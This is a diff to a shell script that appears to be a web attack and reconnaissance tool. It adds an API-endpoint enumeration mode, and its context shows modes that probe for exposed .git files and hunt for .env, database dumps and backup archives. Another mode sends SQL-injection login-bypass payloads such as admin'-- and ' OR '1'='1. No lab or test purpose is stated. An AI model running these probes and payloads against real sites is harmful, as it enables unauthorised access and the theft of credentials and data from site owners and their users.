@@ -23,6 +23,10 @@ case "$mode" in
     for p in /.git/HEAD /.git/config /.git/index /.git/logs/HEAD; do get "$p"; done ;;
   backup_hunt)
     for p in /backup.zip /backup.tar.gz /db.sql /site.bak /.env /config.php.bak; do get "$p"; done ;;
+  api_enum)
+    for p in /api /api/v1 /api/v2 /api/users /api/users/1 /api/products /api/orders \
+             /rest /rest/user/login /graphql /swagger.json /swagger-ui /openapi.json \
+             /.well-known/openapi.json /v2/api-docs /actuator /actuator/health; do get "$p"; done ;;
   sqli_login)
     post "/login" "username=admin'--&password=x"
     post "/login" "username=admin'%20OR%20'1'='1&password=x" ;;
